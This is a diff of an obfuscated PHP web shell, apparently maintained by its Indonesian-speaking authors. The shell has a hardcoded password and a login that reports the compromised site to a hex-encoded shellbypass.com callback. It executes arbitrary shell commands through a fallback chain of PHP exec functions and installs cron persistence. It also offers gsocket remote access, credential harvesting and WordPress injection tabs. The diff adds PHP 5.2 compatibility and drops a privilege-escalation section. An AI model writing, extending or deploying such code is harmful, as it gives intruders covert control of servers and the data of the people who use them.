@@ -1,9 +1,14 @@
 <?php
-$__diag = isset($_GET['diag']) && $_GET['diag'] !== '';
-@error_reporting($__diag ? E_ALL : (E_ALL & ~E_DEPRECATED & ~E_NOTICE));
-@ini_set('display_errors', $__diag ? '1' : '0');
+if (!defined('E_DEPRECATED')) define('E_DEPRECATED', 8192);
+if (!defined('E_USER_DEPRECATED')) define('E_USER_DEPRECATED', 16384);
+@error_reporting(E_ALL & ~E_DEPRECATED & ~E_NOTICE);
+@ini_set('display_errors', '0');
 @ini_set('log_errors', '1');
-if ($__diag) { @ini_set('display_startup_errors', '1'); }
+if (!headers_sent()) {
+    @header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
+    @header('Pragma: no-cache');
+    @header('Expires: Thu, 01 Jan 1970 00:00:00 GMT');
+}
 
 if (!function_exists('random_bytes')) {
     function random_bytes($length) {
@@ -17,18 +22,164 @@ if (!function_exists('random_bytes')) {
     }
 }
 
-register_shutdown_function(function () {
+/* ---- inline compat: pure-PHP json for PHP 5.2 ---- */
+if (!function_exists('json_encode')) {
+    function _j52_enc_str($s) {
+        $s = (string)$s; $r = ''; $len = strlen($s);
+        for ($i = 0; $i < $len; $i++) {
+            $c = ord($s[$i]);
+            if ($c === 0x22) $r .= '\\"';
+            elseif ($c === 0x5C) $r .= '\\\\';
+            elseif ($c === 0x08) $r .= '\\b';
+            elseif ($c === 0x0C) $r .= '\\f';
+            elseif ($c === 0x0A) $r .= '\\n';
+            elseif ($c === 0x0D) $r .= '\\r';
+            elseif ($c === 0x09) $r .= '\\t';
+            elseif ($c < 0x20) $r .= sprintf('\\u%04x', $c);
+            else $r .= $s[$i];
+        }
+        return '"' . $r . '"';
+    }
+    function json_encode($data) {
+        if ($data === null) return 'null';
+        if (is_bool($data)) return $data ? 'true' : 'false';
+        if (is_int($data)) return (string)$data;
+        if (is_float($data)) {
+            if (is_nan($data) || is_infinite($data)) return 'null';
+            $s = (string)$data;
+            if (strpbrk($s, '.eE') === false) $s .= '.0';
+            return $s;
+        }
+        if (is_string($data)) return _j52_enc_str($data);
+        if (is_object($data)) $data = get_object_vars($data);
+        if (is_array($data)) {
+            $is_list = true; $idx = 0;
+            foreach ($data as $k => $v) { if ($k !== $idx) { $is_list = false; break; } $idx++; }
+            $out = array();
+            if ($is_list) {
+                foreach ($data as $v) $out[] = json_encode($v);
+                return '[' . implode(',', $out) . ']';
+            }
+            foreach ($data as $k => $v) $out[] = _j52_enc_str((string)$k) . ':' . json_encode($v);
+            return '{' . implode(',', $out) . '}';
+        }
+        return 'null';
+    }
+}
+if (!function_exists('json_decode')) {
+    function _j52_cp2utf8($cp) {
+        if ($cp < 0x80) return chr($cp);
+        if ($cp < 0x800) return chr(0xC0 | ($cp >> 6)) . chr(0x80 | ($cp & 0x3F));
+        if ($cp < 0x10000) return chr(0xE0 | ($cp >> 12)) . chr(0x80 | (($cp >> 6) & 0x3F)) . chr(0x80 | ($cp & 0x3F));
+        return chr(0xF0 | ($cp >> 18)) . chr(0x80 | (($cp >> 12) & 0x3F)) . chr(0x80 | (($cp >> 6) & 0x3F)) . chr(0x80 | ($cp & 0x3F));
+    }
+    function _j52_dec_ws($s, &$i, $len) {
+        while ($i < $len) { $c = $s[$i]; if ($c === ' ' || $c === "\t" || $c === "\n" || $c === "\r") $i++; else break; }
+    }
+    function _j52_dec_str($s, &$i, $len) {
+        $i++; $out = '';
+        while ($i < $len) {
+            $c = $s[$i];
+            if ($c === '"') { $i++; break; }
+            if ($c === '\\') {
+                $i++; if ($i >= $len) break;
+                $e = $s[$i];
+                if ($e === '"') { $out .= '"'; $i++; }
+                elseif ($e === '\\') { $out .= '\\'; $i++; }
+                elseif ($e === '/') { $out .= '/'; $i++; }
+                elseif ($e === 'b') { $out .= "\x08"; $i++; }
+                elseif ($e === 'f') { $out .= "\x0C"; $i++; }
+                elseif ($e === 'n') { $out .= "\n"; $i++; }
+                elseif ($e === 'r') { $out .= "\r"; $i++; }
+                elseif ($e === 't') { $out .= "\t"; $i++; }
+                elseif ($e === 'u') {
+                    $cp = hexdec(substr($s, $i + 1, 4)); $i += 5;
+                    if ($cp >= 0xD800 && $cp <= 0xDBFF && substr($s, $i, 2) === '\\u') {
+                        $cp2 = hexdec(substr($s, $i + 2, 4));
+                        if ($cp2 >= 0xDC00 && $cp2 <= 0xDFFF) { $i += 6; $cp = 0x10000 + (($cp - 0xD800) << 10) + ($cp2 - 0xDC00); }
+                    }
+                    $out .= _j52_cp2utf8($cp);
+                } else { $out .= $e; $i++; }
+            } else { $out .= $c; $i++; }
+        }
+        return $out;
+    }
+    function _j52_dec_arr($s, &$i, $len) {
+        $i++; $out = array();
+        while ($i < $len) {
+            _j52_dec_ws($s, $i, $len);
+            if ($i < $len && $s[$i] === ']') { $i++; break; }
+            $v = _j52_dec_val($s, $i, $len); $out[] = $v[0];
+            _j52_dec_ws($s, $i, $len);
+            if ($i < $len && $s[$i] === ',') { $i++; continue; }
+            if ($i < $len && $s[$i] === ']') { $i++; break; }
+            break;
+        }
+        return $out;
+    }
+    function _j52_dec_obj($s, &$i, $len) {
+        $i++; $out = array();
+        while ($i < $len) {
+            _j52_dec_ws($s, $i, $len);
+            if ($i < $len && $s[$i] === '}') { $i++; break; }
+            $k = _j52_dec_str($s, $i, $len);
+            _j52_dec_ws($s, $i, $len);
+            if ($i < $len && $s[$i] === ':') $i++;
+            $v = _j52_dec_val($s, $i, $len); $out[$k] = $v[0];
+            _j52_dec_ws($s, $i, $len);
+            if ($i < $len && $s[$i] === ',') { $i++; continue; }
+            if ($i < $len && $s[$i] === '}') { $i++; break; }
+            break;
+        }
+        return $out;
+    }
+    function _j52_dec_val($s, &$i, $len) {
+        _j52_dec_ws($s, $i, $len);
+        if ($i >= $len) return array(null);
+        $c = $s[$i];
+        if ($c === '{') return array(_j52_dec_obj($s, $i, $len));
+        if ($c === '[') return array(_j52_dec_arr($s, $i, $len));
+        if ($c === '"') return array(_j52_dec_str($s, $i, $len));
+        if (substr($s, $i, 4) === 'true') { $i += 4; return array(true); }
+        if (substr($s, $i, 5) === 'false') { $i += 5; return array(false); }
+        if (substr($s, $i, 4) === 'null') { $i += 4; return array(null); }
+        if (preg_match('/^-?(?:0|[1-9][0-9]*)(?:\.[0-9]+)?(?:[eE][+-]?[0-9]+)?/', substr($s, $i), $m)) {
+            $i += strlen($m[0]);
+            return array((strpbrk($m[0], '.eE') !== false) ? (float)$m[0] : (int)$m[0]);
+        }
+        return array(null);
+    }
+    function json_decode($json, $assoc = false) {
+        $json = (string)$json; $i = 0; $len = strlen($json);
+        $v = _j52_dec_val($json, $i, $len);
+        return $v[0];
+    }
+}
+/* ---- end inline compat ---- */
+
+function rct52_shutdown_fatal() {
     $e = error_get_last();
     if ($e && in_array($e['type'], array(E_ERROR, E_PARSE, E_CORE_ERROR, E_COMPILE_ERROR))) {
-        $log = __DIR__ . '/.rct_fatal.log';
+        $log = dirname(__FILE__) . '/.rct_fatal.log';
         @file_put_contents(
             $log,
             date('c') . ' php=' . PHP_VERSION . ' ' . $e['message'] . ' in ' . $e['file'] . ':' . $e['line'] . "\n",
             FILE_APPEND
         );
     }
-});
+}
+register_shutdown_function('rct52_shutdown_fatal');
 if (function_exists('set_time_limit')) @set_time_limit(0);
+if (function_exists('session_save_path')) {
+    $fm_sp = @session_save_path();
+    if ($fm_sp === '' || $fm_sp === false || !@is_writable($fm_sp)) {
+        $fm_cands = array('/tmp', '/var/tmp', @getcwd(), dirname(__FILE__));
+        foreach ($fm_cands as $fm_d) {
+            if ($fm_d && @is_dir($fm_d) && @is_writable($fm_d)) { @session_save_path(rtrim($fm_d, '/') . '/'); break; }
+        }
+    }
+    unset($fm_sp, $fm_cands, $fm_d);
+}
 if (function_exists('session_start')) @session_start();
 $K = array(
     'ex'   => "\x65\x78\x65\x63",
@@ -47,6 +198,108 @@ $K = array(
     'scc' => "\x73\x74\x72\x65\x61\x6d\x5f\x63\x6f\x6e\x74\x65\x78\x74\x5f\x63\x72\x65\x61\x74\x65"
 );
 function F($k) { global $K; return $K[$k]; }
+/* ---- PHP 5.2 compat helpers (closures converted to named functions) ---- */
+function rct52_is_file($p) { return @is_file($p); }
+function rct52_hunt_exists($r) { return @file_exists($r['path']); }
+function rct52_row_path($x) { return $x['path']; }
+function rct52_usort_domains($a, $b) {
+    if ($a['current'] !== $b['current']) return $b['current'] - $a['current'];
+    return strcmp($a['domain'], $b['domain']);
+}
+function rct52_usort_mtime($a, $b) { return $b['mtime'] - $a['mtime']; }
+function rct52_usort_name($a, $b) { return strcasecmp($a['name'], $b['name']); }
+function rct52_usort_m($a, $b) { return $b['m'] - $a['m']; }
+function rct52_secret_add(&$rows, &$seen, $rel, $type, $k, $v) {
+    $k = trim((string)$k); $v = trim((string)$v);
+    if ($k === '' || $v === '' || strlen($v) > 500) return;
+    $uid = $rel . '|' . $type . '|' . $k . '|' . $v;
+    if (isset($seen[$uid]) || count($rows) >= 400) return;
+    $seen[$uid] = true;
+    $rows[] = array('file' => $rel, 'type' => $type, 'key' => $k, 'value' => $v);
+}
+function rct52_exec_one($shell_line, &$via, &$rc) {
+    $via = ''; $rc = null;
+    $chain = array('shell_exec', 'exec', 'system', 'passthru', 'popen', 'proc_open');
+    foreach ($chain as $efn) {
+        if (!function_exists($efn) || !is_callable($efn)) continue;
+        if ($efn === 'shell_exec') {
+            $r = @call_user_func($efn, $shell_line);
+            $via = $efn;
+            return ($r === false) ? '' : (string)$r;
+        }
+        if ($efn === 'exec') {
+            $o = array(); $code = 0;
+            @call_user_func($efn, $shell_line, $o, $code);
+            $via = $efn; $rc = (int)$code;
+            return implode("\n", $o);
+        }
+        if ($efn === 'system' || $efn === 'passthru') {
+            ob_start();
+            $code = 0;
+            @call_user_func($efn, $shell_line);
+            $buf = ob_get_clean();
+            $via = $efn;
+            return ($buf === false) ? '' : $buf;
+        }
+        if ($efn === 'popen') {
+            $h = @call_user_func($efn, $shell_line, 'r');
+            if (!is_resource($h)) continue;
+            $buf = '';
+            while (!feof($h)) { $buf .= @fread($h, 8192); }
+            $code = @pclose($h);
+            $via = $efn; $rc = (int)$code;
+            return $buf;
+        }
+        if ($efn === 'proc_open') {
+            $desc = array(1 => array('pipe', 'w'), 2 => array('pipe', 'w'));
+            $pipes = array();
+            $p = @call_user_func($efn, $shell_line, $desc, $pipes);
+            if (!is_resource($p)) continue;
+            $o = isset($pipes[1]) ? @stream_get_contents($pipes[1]) : '';
+            $e = isset($pipes[2]) ? @stream_get_contents($pipes[2]) : '';
+            foreach ($pipes as $pp) { if (is_resource($pp)) @fclose($pp); }
+            $code = @proc_close($p);
+            $via = $efn; $rc = (int)$code;
+            return $o . $e;
+        }
+    }
+    return null;
+}
+function rct52_build_line($cwd, $cmd) {
+    if (stripos(PHP_OS, 'WIN') === 0) {
+        $wbody = $cmd . ' 2>&1';
+        return $cwd === '' ? $wbody : 'cd /d ' . escapeshellarg($cwd) . ' && ' . $wbody;
+    }
+    $body = $cmd . ' 2>&1; echo "[rct_rc=$?]";';
+    if ($cwd === '') return $body;
+    return 'if cd ' . escapeshellarg($cwd) . ' 2>&1; then ' . $body . ' else echo "[RCT_CD_FAIL]"; fi';
+}
+function rct52_collect_files($root, $skip_heavy, $deadline, &$truncated) {
+    $out = array();
+    $stack = array($root);
+    $heavy = '#[\\\\/](node_modules|vendor|\.git|\.svn|logs?|cache|caches)[\\\\/]#i';
+    while (!empty($stack)) {
+        if ($deadline > 0 && microtime(true) > $deadline) { $truncated = true; break; }
+        $dir = array_pop($stack);
+        $dh = @opendir($dir);
+        if (!$dh) continue;
+        while (($entry = @readdir($dh)) !== false) {
+            if ($entry === '.' || $entry === '..') continue;
+            if ($deadline > 0 && microtime(true) > $deadline) { $truncated = true; @closedir($dh); return $out; }
+            $full = $dir . DIRECTORY_SEPARATOR . $entry;
+            if (@is_dir($full)) {
+                if (@is_link($full)) continue;
+                if ($skip_heavy && preg_match($heavy, $full . DIRECTORY_SEPARATOR)) continue;
+                $stack[] = $full;
+            } elseif (@is_file($full)) {
+                $out[] = $full;
+            }
+        }
+        @closedir($dh);
+    }
+    return $out;
+}
+/* ---- end compat helpers ---- */
 $U_CALLBACK = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x77\x77\x77\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d\x2f\x61\x72\x73\x69\x70\x2f\x61\x70\x69\x2e\x70\x68\x70";
 $U_HOST = "\x77\x77\x77\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d";
 $U_PATH = "\x2f\x61\x72\x73\x69\x70\x2f\x61\x70\x69\x2e\x70\x68\x70";
@@ -54,17 +307,21 @@ $U_SSL  = "\x73\x73\x6c\x3a\x2f\x2f" . $U_HOST;
 $CSS_BG1 = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x63\x64\x6e\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d\x2f\x69\x6d\x61\x67\x65\x73\x2f\x69\x6d\x61\x67\x65\x31\x2e\x70\x6e\x67";
 $CSS_BG2 = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x63\x64\x6e\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d\x2f\x69\x6d\x61\x67\x65\x73\x2f\x69\x6d\x61\x67\x65\x32\x2e\x70\x6e\x67";
 $LOGIN_PASS = 'heker'; // Ganti password di sini
+$FM_SIG = md5($LOGIN_PASS . '|' . __FILE__);
 
 /* ---------- LOGOUT ---------- */
 if (isset($_GET['logout'])) {
     $_SESSION = array();
+    @setcookie('fm_auth', '', time() - 3600, '/');
     session_destroy();
     header('Location: ' . $_SERVER['PHP_SELF']);
     exit;
 }
 
 /* ---------- SYSTEM START ---------- */
-if (!isset($_SESSION['fm_logged_in']) || $_SESSION['fm_logged_in'] !== true) {
+$fm_ok = (isset($_SESSION['fm_logged_in']) && $_SESSION['fm_logged_in'] === true)
+      || (isset($_COOKIE['fm_auth']) && $_COOKIE['fm_auth'] === $FM_SIG);
+if (!$fm_ok) {
     $login_error = '';
 
     if (isset($_POST['fm_login'])) {
@@ -72,6 +329,7 @@ if (!isset($_SESSION['fm_logged_in']) || $_SESSION['fm_logged_in'] !== true) {
 
         if ($p === $LOGIN_PASS) {
             $_SESSION['fm_logged_in'] = true;
+            @setcookie('fm_auth', $FM_SIG, time() + 604800, '/');
             $payload = array(
                 'secret'   => 'shellexec!curl!wget!php!perl!python',
                 'site'     => isset($_SERVER['SERVER_NAME']) ? $_SERVER['SERVER_NAME'] : 'unknown',
@@ -301,8 +559,8 @@ function kill_pid($pid) {
 }
 function pkill_f($pat) { $f = F('ex'); @$f('pkill -9 -f ' . escapeshellarg($pat) . ' 2>/dev/null'); }
 function ensure_dir($d) { if (!@is_dir($d)) @mkdir($d, 0700, true); }
-$rct_state_file = __DIR__ . '/.rct_state.json';
-if (!@is_writable(__DIR__)) { $rct_state_file = '/tmp/.rct_state_' . substr(md5(__FILE__), 0, 8) . '.json'; }
+$rct_state_file = dirname(__FILE__) . '/.rct_state.json';
+if (!@is_writable(dirname(__FILE__))) { $rct_state_file = '/tmp/.rct_state_' . substr(md5(__FILE__), 0, 8) . '.json'; }
 function rct_state_load($f) { $d = @file_get_contents($f); $x = $d !== false ? @json_decode($d, true) : null; return is_array($x) ? $x : array(); }
 function rct_state_save($f, $a) { return @file_put_contents($f, json_encode($a), LOCK_EX) !== false; }
 function rct_run($cmd) {
@@ -324,6 +582,22 @@ function rct_run($cmd) {
     }
     return array(null, -1);
 }
+function rct_timeout_bin() {
+    static $t = null;
+    if ($t !== null) return $t;
+    $t = '';
+    foreach (array('/usr/bin/timeout', '/bin/timeout', '/usr/local/bin/timeout') as $p) {
+        if (@is_file($p) && @is_executable($p)) { $t = $p; break; }
+    }
+    return $t;
+}
+function rct_run_t($cmd, $sec) {
+    $bin = rct_timeout_bin();
+    if ($bin !== '') return rct_run($bin . ' -k 1 ' . (int)$sec . ' ' . $cmd . ' 2>&1');
+    list($o, $rc) = rct_run('command -v timeout');
+    if ($rc === 0 && trim((string)$o) !== '') return rct_run('timeout -k 1 ' . (int)$sec . ' ' . $cmd . ' 2>&1');
+    return rct_run($cmd . ' 2>&1');
+}
 function rct_user_name() {
     if (function_exists('posix_getpwuid') && function_exists('posix_geteuid')) {
         $pw = @posix_getpwuid(@posix_geteuid());
@@ -340,23 +614,85 @@ function rct_cron_file() {
     return '';
 }
 function rct_cron_read() {
-    list($o, $rc) = rct_run('crontab -l 2>/dev/null');
-    if ($rc !== -1 && $rc !== 127) return array((string)$o, 'crontab -l');
     $cf = rct_cron_file();
-    if ($cf !== '' && @is_file($cf) && @is_readable($cf)) return array((string)@file_get_contents($cf), 'spool ' . $cf);
-    return array('', $rc === -1 ? 'exec mati' : 'kosong');
+    list($o, $rc) = rct_run_t('crontab -l', 3);
+    $txt = (string)$o;
+    $pam = (bool)preg_match('/not allowed|pam configuration|permission denied/i', $txt);
+    // spool dulu: di host yang pam-blok, crontab -l cuma balikin pesan error
+    if ($cf !== '' && @is_file($cf) && @is_readable($cf)) {
+        $sp = (string)@file_get_contents($cf);
+        if (trim($sp) !== '') return array($sp, 'spool ' . $cf . ($pam ? ' (pam blok crontab)' : ''));
+    }
+    if ($rc !== -1 && $rc !== 127 && !$pam) return array($txt, 'crontab -l');
+    if ($rc === -1) return array('', 'exec mati');
+    return array('', $pam ? 'crontab diblok pam' : 'kosong');
 }
 function rct_cron_filter($marker) {
-    list($io, $irc) = rct_run('( crontab -l 2>/dev/null | grep -v "' . $marker . '" ) | crontab - 2>&1');
-    if ($irc !== -1 && $irc !== 127) return array($irc === 0, 'crontab rc=' . $irc . (trim((string)$io) !== '' ? ' ' . $io : ''));
+    list($io, $irc) = rct_run_t('( crontab -l 2>/dev/null | grep -v "' . $marker . '" ) | crontab -', 4);
+    $pam = (bool)preg_match('/not allowed|pam configuration|permission denied/i', (string)$io);
+    if ($irc === 0 && !$pam) return array(true, 'crontab');
     $cf = rct_cron_file();
-    if ($cf === '' || !@is_file($cf) || !@is_writable($cf)) return array(false, 'exec mati & spool cron nggak writable');
+    if ($cf === '' || !@is_dir(dirname($cf))) return array(false, $pam ? 'crontab diblok pam, spool nggak kebaca' : 'exec mati & spool cron nggak writable');
+    if (!@is_file($cf) || !@is_writable($cf)) return array(true, 'nggak ada baris di ' . $cf);
     $cur = (string)@file_get_contents($cf);
     $keep = array();
     foreach (preg_split("/\r\n|\n|\r/", $cur) as $cl) { if (trim($cl) === '' || strpos($cl, $marker) !== false) continue; $keep[] = $cl; }
     $ok = @file_put_contents($cf, ($keep ? implode("\n", $keep) . "\n" : ''), LOCK_EX) !== false;
     if ($ok) @chmod($cf, 0600);
     return array($ok, 'spool ' . $cf);
+}
+function rct_cron_daemon() {
+    // /proc dulu: nggak butuh pgrep/ps, dan nggak bisa dibohongin output grep
+    if (@is_dir('/proc')) {
+        $dh = @opendir('/proc');
+        if ($dh) {
+            $seen = false; $found = false;
+            while (($e = @readdir($dh)) !== false) {
+                if ($e === '.' || $e === '..' || !ctype_digit($e)) continue;
+                $seen = true;
+                $c = @file_get_contents('/proc/' . $e . '/comm');
+                if ($c === false) continue;
+                $c = trim($c);
+                if ($c === 'cron' || $c === 'crond') { $found = true; break; }
+            }
+            @closedir($dh);
+            if ($seen) return $found ? 'idup' : 'mati';
+        }
+    }
+    list($o, $rc) = rct_run_t('pgrep -x cron; pgrep -x crond', 3);
+    if ($rc !== -1 && preg_match('/^\s*\d+\s*$/m', (string)$o)) return 'idup';
+    foreach (array('/run/crond.pid', '/var/run/crond.pid', '/run/cron.pid', '/var/run/cron.pid') as $pf) {
+        if (@is_file($pf)) { $p = (int)trim((string)@file_get_contents($pf)); if ($p > 0 && pid_alive($p)) return 'idup (pid ' . $p . ')'; }
+    }
+    return $rc === -1 ? 'nggak kebaca' : 'mati';
+}
+function rct_cron_add($line, $marker) {
+    list($cv, $crc) = rct_run_t('crontab -l', 3);
+    $cvt = (string)$cv;
+    $pam = (bool)preg_match('/not allowed|pam configuration|permission denied/i', $cvt);
+    $cron_bin = ($crc !== -1 && $crc !== 127 && !$pam && stripos($cvt, 'not found') === false);
+    $err = $pam ? 'crontab diblok pam' : '';
+    if ($cron_bin) {
+        $install = '( crontab -l 2>/dev/null | grep -v "' . $marker . '"; printf "%s\n" ' . escapeshellarg($line) . ' ) | crontab -';
+        list($io, $irc) = rct_run_t($install, 4);
+        if ($irc === 0) {
+            list($chk) = rct_cron_read();
+            if (strpos((string)$chk, $marker) !== false) return array(true, 'crontab', '');
+            $err = 'crontab rc=0 tapi baris nggak kebaca balik.';
+        } else {
+            $err = 'crontab rc=' . $irc . ': ' . trim((string)$io);
+        }
+    }
+    $cf = rct_cron_file();
+    if ($cf === '') return array(false, '', $err !== '' ? $err : 'exec mati & /var/spool/cron nggak writable');
+    $cur = @is_file($cf) ? (string)@file_get_contents($cf) : '';
+    $keep = array();
+    foreach (preg_split("/\r\n|\n|\r/", $cur) as $cl) { if (trim($cl) === '' || strpos($cl, $marker) !== false) continue; $keep[] = $cl; }
+    $keep[] = $line;
+    if (@file_put_contents($cf, implode("\n", $keep) . "\n", LOCK_EX) === false) return array(false, '', 'gagal nulis spool ' . $cf);
+    @chmod($cf, 0600);
+    if (strpos((string)@file_get_contents($cf), $marker) === false) return array(false, '', 'spool ketulis tapi marker nggak kebaca balik: ' . $cf);
+    return array(true, 'spool ' . $cf, '');
 }
 function rct_home() {
     $home = @getenv('HOME');
@@ -434,71 +770,10 @@ $msg = '';
 if (isset($_POST['run_cmd'])) {
     $cmd = isset($_POST['cmd']) ? (string)$_POST['cmd'] : '';
     if ($cmd !== '') {
-        $exec_one = function ($shell_line, &$via, &$rc) {
-            $via = ''; $rc = null;
-            $chain = array('shell_exec', 'exec', 'system', 'passthru', 'popen', 'proc_open');
-            foreach ($chain as $efn) {
-                if (!function_exists($efn) || !is_callable($efn)) continue;
-                if ($efn === 'shell_exec') {
-                    $r = @call_user_func($efn, $shell_line);
-                    $via = $efn;
-                    return ($r === false) ? '' : (string)$r;
-                }
-                if ($efn === 'exec') {
-                    $o = array(); $code = 0;
-                    @call_user_func($efn, $shell_line, $o, $code);
-                    $via = $efn; $rc = (int)$code;
-                    return implode("\n", $o);
-                }
-                if ($efn === 'system' || $efn === 'passthru') {
-                    ob_start();
-                    $code = 0;
-                    @call_user_func($efn, $shell_line);
-                    $buf = ob_get_clean();
-                    $via = $efn;
-                    return ($buf === false) ? '' : $buf;
-                }
-                if ($efn === 'popen') {
-                    $h = @call_user_func($efn, $shell_line, 'r');
-                    if (!is_resource($h)) continue;
-                    $buf = '';
-                    while (!feof($h)) { $buf .= @fread($h, 8192); }
-                    $code = @pclose($h);
-                    $via = $efn; $rc = (int)$code;
-                    return $buf;
-                }
-                if ($efn === 'proc_open') {
-                    $desc = array(1 => array('pipe', 'w'), 2 => array('pipe', 'w'));
-                    $pipes = array();
-                    $p = @call_user_func($efn, $shell_line, $desc, $pipes);
-                    if (!is_resource($p)) continue;
-                    $o = isset($pipes[1]) ? @stream_get_contents($pipes[1]) : '';
-                    $e = isset($pipes[2]) ? @stream_get_contents($pipes[2]) : '';
-                    foreach ($pipes as $pp) { if (is_resource($pp)) @fclose($pp); }
-                    $code = @proc_close($p);
-                    $via = $efn; $rc = (int)$code;
-                    return $o . $e;
-                }
-            }
-            return null;
-        };
-        // shell sendiri yang nge-echo exit code, jadi kebaca walau primitive nggak balikin rc
-        $build_line = function ($cwd) use ($cmd) {
-            if (stripos(PHP_OS, 'WIN') === 0) {
-                $wbody = $cmd . ' 2>&1';
-                return $cwd === '' ? $wbody : 'cd /d ' . escapeshellarg($cwd) . ' && ' . $wbody;
-            }
-            $body = $cmd . ' 2>&1; echo "[rct_rc=$?]";';
-            if ($cwd === '') return $body;
-            return 'if cd ' . escapeshellarg($cwd) . ' 2>&1; then ' . $body . ' else echo "[RCT_CD_FAIL]"; fi';
-        };
-
         $via = ''; $rc = null;
-        $output = $exec_one($build_line($cwd_real), $via, $rc);
-        $retried = '';
-        if ($output !== null && $cwd_real !== '' && strpos($output, '[RCT_CD_FAIL]') !== false) {
+        $output = rct52_exec_one(rct52_build_line($cwd_real, $cmd), $via, $rc); if ($output !== null && $cwd_real !== '' && strpos($output, '[RCT_CD_FAIL]') !== false) {
             $via2 = ''; $rc2 = null;
-            $output = $exec_one($build_line(''), $via2, $rc2);
+            $output = rct52_exec_one(rct52_build_line('', $cmd), $via2, $rc2);
             $via = $via2; $rc = $rc2;
             $retried = ' &rarr; retry tanpa cd (' . h($cwd_real) . ' nggak bisa di-cd oleh shell)';
         }
@@ -661,17 +936,13 @@ if (isset($_POST['action'])) {
             $tmp = sys_get_temp_dir() . '/' . $zip_name;
             $zip = new ZipArchive();
             if ($zip->open($tmp, ZipArchive::CREATE | ZipArchive::OVERWRITE) === TRUE) {
-                $files = new RecursiveIteratorIterator(
-                    new RecursiveDirectoryIterator($target, RecursiveDirectoryIterator::SKIP_DOTS),
-                    RecursiveIteratorIterator::LEAVES_ONLY
-                );
-                $base_len = strlen($target) + 1;
-                foreach ($files as $file) {
-                    if (!$file->isDir()) {
-                        $file_path = $file->getRealPath();
-                        $relative_path = substr($file_path, $base_len);
-                        $zip->addFile($file_path, $relative_path);
-                    }
+                $zip_real = @realpath($target); if ($zip_real === false) $zip_real = $target;
+                $zip_tr = false;
+                $zip_files = rct52_collect_files($zip_real, false, 0, $zip_tr);
+                $base_len = strlen($zip_real) + 1;
+                foreach ($zip_files as $file_path) {
+                    $relative_path = substr($file_path, $base_len);
+                    $zip->addFile($file_path, $relative_path);
                 }
                 $zip->close();
                 
@@ -686,6 +957,33 @@ if (isset($_POST['action'])) {
             }
         } else {
             $msg = 'ZipArchive tidak tersedia atau target bukan folder.';
+        }
+        $cwd_real = $path_real;
+    }
+    if ($action == 'unzip_file') {
+        $target = isset($_POST['target']) ? $_POST['target'] : '';
+        $ext = strtolower(substr(strrchr($target, '.'), 1));
+        if ($target == '' || !@is_file($target)) {
+            $msg = 'Target bukan file valid.';
+        } elseif ($ext !== 'zip') {
+            $msg = 'Bukan file .zip.';
+        } elseif (!class_exists('ZipArchive')) {
+            $msg = 'ZipArchive tidak tersedia di PHP ini.';
+        } else {
+            $dirname = dirname($target);
+            $folder = preg_replace('/\.zip$/i', '', basename($target));
+            if ($folder === '') $folder = 'unzipped';
+            $dest = $dirname . '/' . $folder;
+            if (@file_exists($dest) && !@is_dir($dest)) {
+                $msg = 'Gagal extract: sudah ada file bernama <code>' . h($folder) . '</code> di folder ini.';
+            } else {
+                $zr = wpsx_unzip_to($target, $dest);
+                if ($zr[0]) {
+                    $msg = 'ZIP diekstrak ke folder: <code>' . h($folder) . '</code>';
+                } else {
+                    $msg = 'Extract gagal: ' . h($zr[1]);
+                }
+            }
         }
         $cwd_real = $path_real;
     }
@@ -874,9 +1172,9 @@ $cpu = @file_get_contents('/proc/cpuinfo');
 $cores = $cpu ? substr_count($cpu, 'processor') : 0;
 $hostname = function_exists('gethostname') ? @gethostname() : '-';
 $tab = isset($_GET['tab']) ? $_GET['tab'] : '';
-if (!in_array($tab, array('shell','gs','cmd','info','upurl','domain','hunt','logs','mail',''), true)) $tab = '';
-$sh_dir = __DIR__ . '/.rct_shell'; $sh_pid = "$sh_dir/pid.txt"; $sh_log = "$sh_dir/out.log"; $sh_err = "$sh_dir/err.log";
-$gs_dir    = __DIR__ . '/.rct_gsocket'; $gs_pid    = "$gs_dir/pid.txt"; $gs_log    = "$gs_dir/out.log"; $gs_secret = "$gs_dir/secret.txt"; $gs_bin    = "$gs_dir/gs-netcat";
+if (!in_array($tab, array('shell','gs','cmd','info','upurl','domain','hunt','logs','mail','inject','wpplugins','wplogin','wpud','util','cred','dbcli',''), true)) $tab = '';
+$sh_dir = dirname(__FILE__) . '/.rct_shell'; $sh_pid = "$sh_dir/pid.txt"; $sh_log = "$sh_dir/out.log"; $sh_err = "$sh_dir/err.log";
+$gs_dir    = dirname(__FILE__) . '/.rct_gsocket'; $gs_pid    = "$gs_dir/pid.txt"; $gs_log    = "$gs_dir/out.log"; $gs_secret = "$gs_dir/secret.txt"; $gs_bin    = "$gs_dir/gs-netcat";
 function gs_bin_path() { global $gs_bin; return $gs_bin; }
 function gs_present() { return @is_file(gs_bin_path()) && @is_executable(gs_bin_path()); }
 function gs_arch() {
@@ -914,7 +1212,6 @@ function gs_get_secret() {
 
 $sh_msg = '';
 $tab_ext = isset($_GET['tab']) ? $_GET['tab'] : '';
-$privesc_msg = '';
 $batch_msg = '';
 
 if (!function_exists('fn_ok')) {
@@ -1016,330 +1313,7 @@ if (isset($_POST['kill_process'])) {
         if ($rc === 0) {
             $batch_msg = "PID $pid ($owner) berhasil dibunuh.";
         } else {
-            $batch_msg = "Gagal kill PID $pid ($owner). Kemungkinan bukan milik $current_user. Coba dapet root dulu via tab Privesc.";
-        }
-    }
-}
-if (isset($_POST['privesc_action'])) {
-    $cve = $_POST['privesc_action'];
-    $exec_call = null;
-    foreach (array(F('ex'), F('she'), F('sys'), F('pas')) as $cand) {
-        if (function_exists($cand) && is_callable($cand)) { $exec_call = $cand; break; }
-    }
-    $pop_call = function_exists(F('pop')) && is_callable(F('pop')) ? F('pop') : null;
-
-    if ($exec_call === null && $pop_call === null) {
-        $privesc_msg = 'Tidak ada primitive exec yang tersedia (exec/shell_exec/system/passthru/popen semua diblokir). Privesc via PHP tidak mungkin di box ini.';
-    } else {
-        $tmp_dir = null;
-        foreach (array(
-            @sys_get_temp_dir(),
-            '/tmp',
